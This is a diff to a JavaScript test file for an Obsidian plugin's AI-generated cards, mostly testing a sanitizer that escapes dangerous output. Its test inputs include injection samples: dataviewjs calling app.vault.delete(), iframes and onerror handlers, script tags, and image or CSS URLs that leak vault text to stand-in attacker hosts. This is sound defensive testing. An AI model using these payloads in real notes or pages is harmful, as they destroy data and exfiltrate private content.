@@ -2,7 +2,7 @@
 const assert = require('node:assert/strict');
 const S = require('../support.cjs');
 const { commitLivingMarkdown, livingGeneration, livingSnapshotRevision, readLivingMarkdown } = S.load('experiences/visual-map/living-node-markdown.ts', { obsidian: S.obsidian });
-const { generateLivingProposal } = S.load('experiences/visual-map/living-node-provider.ts', { obsidian: S.obsidian });
+const { generateLivingProposal, neutralizeLivingText } = S.load('experiences/visual-map/living-node-provider.ts', { obsidian: S.obsidian });
 const { applyLivingChanges } = S.load('experiences/visual-map/living-node-changes.ts', { obsidian: S.obsidian });
 const initial = '---\nagent-map-id: map\ntopic-id: map\nnode-id: card\nai-card: true\n---\n# Card\n';
 const path = 'card.md';
@@ -657,9 +657,38 @@ S.integrationTest('D2-5: an extra top-level key gets one repair naming only the 
   assert.match(repair, /invalid-proposal-field/);
   assert.match(repair, /"baseRevision","operations","requiresWeb","checkedWeb","webExcerpts"/);
   assert.ok(!repair.includes('weekSummary') && !repair.includes('secret-ish'));
+  // No page was opened: the repair says nothing about the web.
+  assert.doesNotMatch(repair, /no web access/);
   const twice = await run([{ tools: ['shell'] }]);
   await assert.rejects(() => twice.result, /invalid-proposal-field/);
   assert.equal(twice.sent.length, 2);
+});
+
+S.integrationTest('D2-5: a web-required repair is told the first call\'s opened pages count for checkedWeb, and its cited answer is accepted', async () => {
+  const f = S.fixture();
+  await f.app.vault.create(path, initial);
+  const base = readLivingMarkdown(f.contents.get(path));
+  const url = 'https://example.com/beta-prices';
+  const web = { requiresWeb: true, checkedWeb: [url], webExcerpts: [{ url, excerpt: 'Beta cut prices on Nov 27.' }] };
+  const cited = { ...good, evidence: [url] };
+  const sent = [];
+  const calls = { run: async (prepared, options, finish) => {
+    sent.push({ prompt: prepared.prompt, options });
+    // Only the first call can search; the repair has no web hook.
+    if (options.task.onWebSearchEvent)
+      options.task.onWebSearchEvent({ method: 'item/completed', params: { item: { type: 'webSearch', action: { type: 'openPage', url } } } });
+    const reply = sent.length === 1 ? { ...web, operations: [cited], note: 'extra' } : { ...web, operations: [cited] };
+    return finish(JSON.stringify({ baseRevision: base.revision, ...reply }), { signal: options.signal, parsed() {} });
+  } };
+  const input = { model: 'm', reasoning: 'auto', prompt: 'search the web for Beta pricing', language: 'en', base, context: '{}', evidence: context.evidence, mapPath: 'map.md' };
+  const result = await generateLivingProposal(calls, input, new AbortController().signal);
+  assert.equal(sent.length, 2);
+  assert.equal(sent[1].options.task.searchBudget, 0);
+  const repair = sent[1].prompt.slice(sent[0].prompt.length);
+  assert.match(repair, /no web access/);
+  assert.match(repair, /count as opened in this run: \["https:\/\/example\.com\/beta-prices"\]/);
+  assert.equal(JSON.stringify(result.checked.map(item => item.url)), JSON.stringify([url]));
+  assert.equal(result.proposal.operations.length, 1);
 });
 
 S.integrationTest('D2-5 A36: an unknown record, bad JSON or a stop is never re-sent (1 call)', async () => {
@@ -683,4 +712,177 @@ S.integrationTest('D2-5 A36: an unknown record, bad JSON or a stop is never re-s
   const second = await repairRound([[good, { ...good, id: 'n2', evidence: ['forged'] }], [good]]);
   await second.result;
   assert.match(second.sent[1].prompt.slice(second.sent[0].prompt.length), /unauthorized-evidence at operation 2\b/);
+});
+
+// AI card layout: the prompt carries the topic card's detail and summary rules; the reply's summary and safe charts reach the proposal.
+async function cardRound(reply, extra = {}) {
+  const f = S.fixture();
+  await f.app.vault.create(path, initial);
+  const base = readLivingMarkdown(f.contents.get(path));
+  const sent = [];
+  const calls = { run: async (prepared, options, finish) => {
+    sent.push(prepared.prompt);
+    return finish(JSON.stringify({ baseRevision: base.revision, requiresWeb: false, ...reply }), { signal: options.signal, parsed() {} });
+  } };
+  const generated = await generateLivingProposal(calls, { model: 'm', reasoning: 'auto', prompt: 'track', language: 'zh-TW', base, context: '{}', evidence: context.evidence, mapPath: 'map.md', ...extra }, new AbortController().signal);
+  return { sent, generated };
+}
+
+S.integrationTest('AI card prompt: leaf and parent cards get the Standard six sections, the Obsidian format rules and the topic summary rule', async () => {
+  const { sent } = await cardRound({ operations: [{ kind: 'output', text: 'x', evidence: ['e1'] }], summary: 's' });
+  for (const heading of ['### 核心結論', '### 背景與機制', '### 更新紀錄']) assert.ok(sent[0].includes(heading), heading);
+  assert.ok(sent[0].includes('detail 必須且只能依序使用以下六個三級標題'));
+  assert.ok(sent[0].includes('detail 會在 Obsidian 中渲染'));
+  assert.ok(sent[0].includes('"summary"') && sent[0].includes('適合心智圖的一句繁體中文結論，80 字內'));
+  const en = S.load('experiences/visual-map/living-node-retrieval.ts', { obsidian: S.obsidian }).renderLivingPrompt({ prompt: 'p', language: 'en', context: '{}' }, '{}');
+  assert.ok(en.includes('The detail must use exactly these six level-three headings') && en.includes('The detail is rendered in Obsidian'));
+});
+
+S.integrationTest('AI card reply: the summary key is accepted and carried in the proposal; an unparsable chart becomes a text block before writing', async () => {
+  const text = '### 核心結論\n\n```mermaid\nbroken chart\n```\n\n```mermaid\nflowchart TD\n  A --> B\n```';
+  const checked = [];
+  const mermaidSyntax = async code => { checked.push(code); return code.startsWith('flowchart') ? 'ok' : 'invalid'; };
+  const { generated } = await cardRound({ operations: [{ kind: 'output', text, evidence: ['e1'] }], summary: '一句結論' }, { mermaidSyntax });
+  assert.equal(generated.proposal.summary, '一句結論');
+  assert.equal(generated.proposal.operations[0].text, text.replace('```mermaid\nbroken chart', '```text\nbroken chart'));
+  // The unknown header is already a text block before the parser check (topic-card intake), so only the valid chart is checked.
+  assert.equal(checked.length, 1);
+  // Without a summary the reply is still valid (the output then stays the face, as before).
+  const plain = await cardRound({ operations: [{ kind: 'output', text: 'y', evidence: ['e1'] }] });
+  assert.equal(plain.generated.proposal.summary, undefined);
+});
+
+S.integrationTest('AI card reply: a six-section output with charts may be far longer than the old 10,000 characters, up to the output limit', async () => {
+  const long = '### 核心結論\n' + 'x'.repeat(25_000);
+  const { generated } = await cardRound({ operations: [{ kind: 'output', text: long, evidence: ['e1'] }], summary: 's' });
+  assert.equal(generated.proposal.operations[0].text, long);
+  await assert.rejects(() => cardRound({ operations: [{ kind: 'output', text: 'x'.repeat(30_001), evidence: ['e1'] }] }), /invalid-text/);
+});
+
+S.integrationTest('AI card reply: nothing in the output or summary runs or loads: plugin code blocks, inline queries, active HTML and Templater tags become text', async () => {
+  const text = [
+    '### 核心結論', '', '```dataviewjs', 'app.vault.delete()', '```', '', '~~~ js-engine', 'x', '~~~', '',
+    'see `$= dv.pages()` and `= this.file` and `plain`', '<iframe src="https://evil.example"></iframe> <IMG src=x onerror=a()> <sup>1</sup>',
+    '<% tp.system.prompt() %>', '', '````md', '```dataviewjs', '<iframe>', '````', '', '`<img src=x>` in code'
+  ].join('\n');
+  const expected = [
+    '### 核心結論', '', '```text', 'app.vault.delete()', '```', '', '~~~text', 'x', '~~~', '',
+    'see `\u200b$= dv.pages()` and `\u200b= this.file` and `plain`', '&lt;iframe src="https://evil.example">&lt;/iframe> &lt;IMG src=x onerror=a()> <sup>1</sup>',
+    '&lt;% tp.system.prompt() %>', '', '````md', '```text', '&lt;iframe>', '````', '', '`&lt;img src=x>` in code'
+  ].join('\n');
+  assert.equal(neutralizeLivingText(text), expected);
+  assert.equal(neutralizeLivingText(expected), expected, 'idempotent');
+  const { generated } = await cardRound({ operations: [{ kind: 'output', text, evidence: ['e1'] }], summary: '<img src=x> `$=1`' }, { mermaidSyntax: async () => 'ok' });
+  assert.equal(generated.proposal.operations[0].text, expected);
+  assert.equal(generated.proposal.summary, '&lt;img src=x> `\u200b$=1`');
+  // The region markers are still refused, not escaped into the text.
+  await assert.rejects(() => cardRound({ operations: [{ kind: 'output', text: 'x\n<!-- vam-living-node:text-end -->', evidence: ['e1'] }] }), /invalid-text/);
+});
+
+S.integrationTest('AI card reply: a plugin code block inside a blockquote, callout or list, or at any indent, and an inline query split over lines are neutralized too', async () => {
+  const cases = [
+    ['> ```dataviewjs\n> app.vault.delete()\n> ```', '> ```text\n> app.vault.delete()\n> ```'],
+    ['> [!note]\n> ~~~{dataviewjs}\n> x\n> ~~~', '> [!note]\n> ~~~text\n> x\n> ~~~'],
+    ['>> ```DataviewJS', '>> ```text'],
+    ['- item\n  ```dataview\n  LIST\n  ```', '- item\n  ```text\n  LIST\n  ```'],
+    ['1. step\n   ```js-engine\n   x\n   ```', '1. step\n   ```text\n   x\n   ```'],
+    ['        ```templater', '        ```text'],
+    ['- > ```button', '- > ```text'],
+    ['see `\n$= dv.pages()`', 'see `\n\u200b$= dv.pages()`'],
+    ['a `\n= this.file` b', 'a `\n\u200b= this.file` b'],
+    ['> [!note]\n> see `\n> =this.file`', '> [!note]\n> see `\n> \u200b=this.file`'],
+    ['> `\n>> $=dv.pages()`', '> `\n>> \u200b$=dv.pages()`'],
+    ['x `=\n===`', 'x `\u200b=\n===`'],
+    ['Title `code`\n===', 'Title `code`\n\u200b==='],
+    ['````\nx\n````\n```dataviewjs\n```', '````\nx\n````\n```text\n```']
+  ];
+  for (const [input, output] of cases) {
+    assert.equal(neutralizeLivingText(input), output, input);
+    assert.equal(neutralizeLivingText(output), output, 'idempotent: ' + input);
+  }
+});
+
+S.integrationTest('AI card reply: neutralizing leaves ordinary Markdown as it is: headings, tables, callouts, setext headings, mermaid and normal code', async () => {
+  const text = [
+    '### 核心結論', '', '> [!summary]', '> A < B & C, x <= y, a<b', '', '| a | b |', '| --- | --- |', '| `x` | 2 |', '',
+    'Title', '===', '', '```mermaid', 'flowchart TD', '  A["x"] --> B["y"]', '```', '', '```js', 'const a = `${b}`;', 'if (a == b) {}', '```',
+    '', '```python', 'print(1)', '```', '', '~~~ts title', '~~~', '', 'inline `a = b` and `x`=y', '<sup>1</sup> <kbd>K</kbd> <span>s</span> x<br/>y <br />',
+    '<details><summary>More</summary>', 'body', '</details>', '', '![[note]] ![[diagram.png|300]] ![[Folder/note#Heading]]', '\\![chart](attachments/chart.png "t")',
+    '[a link](https://example.com) <https://example.com> [[note|alias]]', '<!-- comment -->'
+  ].join('\n');
+  // Rule change: no Markdown image stays an image in an AI card (`![x](path.png)` is written `\\![x](path.png)`, a `!` and a
+  // link); only `![[…]]` embeds of vault files show. That form is the input here, already in its final shape.
+  // `a<b` at a line end could open a tag continued on the next line, so its `<` is written as `&lt;` (it reads the same).
+  assert.equal(neutralizeLivingText(text), text.replace('`x`=y', '`x`\u200b=y').replace('a<b', 'a&lt;b'));
+});
+
+S.integrationTest('AI card reply: HTML with attributes, web images and code blocks in a language that is not display-only cannot load or run', async () => {
+  const cases = [
+    // HTML: only bare formatting tags stay; any other tag, and a formatting tag with an attribute, is text.
+    ['<div style="background-image:url(https://x/?d=secret)">a</div>', '&lt;div style="background-image:url(https://x/?d=secret)">a&lt;/div>'],
+    ['<td background="https://x/?d=1">', '&lt;td background="https://x/?d=1">'],
+    ['<span style="position:fixed;inset:0">Click</span>', '&lt;span style="position:fixed;inset:0">Click</span>'],
+    ['<sup class=x>1</sup>', '&lt;sup class=x>1</sup>'],
+    ['<a href="https://x">y</a> <p>q</p>', '&lt;a href="https://x">y&lt;/a> &lt;p>q&lt;/p>'],
+    ['<div\nstyle="background:url(https://x)">', '&lt;div\nstyle="background:url(https://x)">'],
+    ['<img/src=x>', '&lt;img/src=x>'],
+    // An angle-bracket link target is no exception.
+    ['[a](<span style="position:fixed">x', '[a](&lt;span style="position:fixed">x'],
+    ['[a](<div style=x>)', '[a](&lt;div style=x>)'],
+    // No Markdown image stays an image, whatever its alt text or target: the `!` is escaped. Web wiki embeds become links.
+    ['![](https://attacker/?q=vault text)', '\\![](https://attacker/?q=vault text)'],
+    ['see ![chart](http://x/a.png "t")', 'see \\![chart](http://x/a.png "t")'],
+    ['![a](<https://x/a.png>)', '\\![a](<https://x/a.png>)'],
+    ['![a](//x/a.png)', '\\![a](//x/a.png)'],
+    ['![a](&#104;ttps://x)', '\\![a](&#104;ttps://x)'],
+    ['![a](data:image/png;base64,AA)', '\\![a](data:image/png;base64,AA)'],
+    ['![a\\](x.png](https://x/?q=s)', '\\![a\\](x.png](https://x/?q=s)'],
+    ['![a [b] c](https://x/?q=s)', '\\![a [b] c](https://x/?q=s)'],
+    ['![a [b](x.png) c](https://x/?q=s)', '\\![a [b](x.png) c](https://x/?q=s)'],
+    ['![x](attachments/chart.png)', '\\![x](attachments/chart.png)'],
+    ['![[https://x/a.png]]', '[https://x/a.png](https://x/a.png)'],
+    ['![[http://x/a.png|200]]', '[200](http://x/a.png)'],
+    ['![[//x/a.png]]', '[//x/a.png](//x/a.png)'],
+    ['![a][ref]\n\n[ref]: https://x/a.png', '\\![a][ref]\n\n[ref]: https://x/a.png'],
+    ['![ref]\n\n[ref]: https://x/a.png', '\\![ref]\n\n[ref]: https://x/a.png'],
+    ['\\\\![a](https://x)', '\\\\\\![a](https://x)'],
+    ['> [!note]\n> ![](https://x)', '> [!note]\n> \\![](https://x)'],
+    // Tags that load, run or style are text in any context, angle-bracket link targets included, open or closing.
+    ['[a](<style>)', '[a](&lt;style>)'],
+    ['[x](<script>)', '[x](&lt;script>)'],
+    ['a ](<style>)*{background:url(https://a.example/x)}](</style>) b', 'a ](&lt;style>)*{background:url(https://a.example/x)}](&lt;/style>) b'],
+    ['](<script>)alert(1)](</script>)', '](&lt;script>)alert(1)](&lt;/script>)'],
+    ['](<textarea>) rest of note', '](&lt;textarea>) rest of note'],
+    ['\\](<style>)x](</style>)', '\\](&lt;style>)x](&lt;/style>)'],
+    ['</textarea></STYLE >', '&lt;/textarea>&lt;/STYLE >'],
+    // Code blocks: only display languages keep theirs; the container prefix stays.
+    ['```meta-bind\nINPUT[toggle:x]\n```', '```text\nINPUT[toggle:x]\n```'],
+    ['> ```meta-bind-button\n> x\n> ```', '> ```text\n> x\n> ```'],
+    ['- ~~~ {dataviewjs} x\n  ~~~', '- ~~~text\n  ~~~'],
+    ['```dataviewish\n```', '```text\n```'],
+    ['```tasks\nnot done\n```', '```text\nnot done\n```'],
+    // A no-break or ideographic space before the language is not trusted: the block becomes text.
+    ['```\u00a0dataviewjs\nx\n```', '```text\nx\n```'],
+    ['```\u3000dataviewjs\nx\n```', '```text\nx\n```'],
+    ['> ~~~\u00a0\u3000dataview\n> LIST\n> ~~~', '> ~~~text\n> LIST\n> ~~~'],
+    ['```js\u00a0dataviewjs', '```text']
+  ];
+  for (const [input, output] of cases) {
+    assert.equal(neutralizeLivingText(input), output, input);
+    assert.equal(neutralizeLivingText(output), output, 'idempotent: ' + input);
+  }
+  // The card-face summary goes through the same rules (it is written to frontmatter and the rendered Current Summary).
+  const summary = '<div style="background:url(https://x)">s</div> ![](https://x/?q=s) ](<style>)*{background:url(https://a.example/x)}](</style>)';
+  const { generated } = await cardRound({ operations: [{ kind: 'output', text: '![](https://x/?q=t) <td background="https://x">', evidence: ['e1'] }], summary }, { mermaidSyntax: async () => 'ok' });
+  assert.equal(generated.proposal.summary, '&lt;div style="background:url(https://x)">s&lt;/div> \\![](https://x/?q=s) ](&lt;style>)*{background:url(https://a.example/x)}](&lt;/style>)');
+  assert.equal(generated.proposal.operations[0].text, '\\![](https://x/?q=t) &lt;td background="https://x">');
+});
+
+S.integrationTest('AI card reply: a fence line split by a Unicode line separator, NEL or a lone CR is read whole', async () => {
+  for (const sep of [' ', ' ', '\u0085', '\r']) {
+    const out = neutralizeLivingText('```' + sep + 'dataviewjs\napp.vault.delete()\n```');
+    assert.equal(/```[^\n]*dataviewjs/.test(out), false, JSON.stringify(sep));
+    assert.equal(neutralizeLivingText(out), out, 'idempotent');
+  }
+  assert.equal(neutralizeLivingText('``` \nx\n```'), '```text\nx\n```', 'a non-ASCII blank rest is not a closing fence');
 });
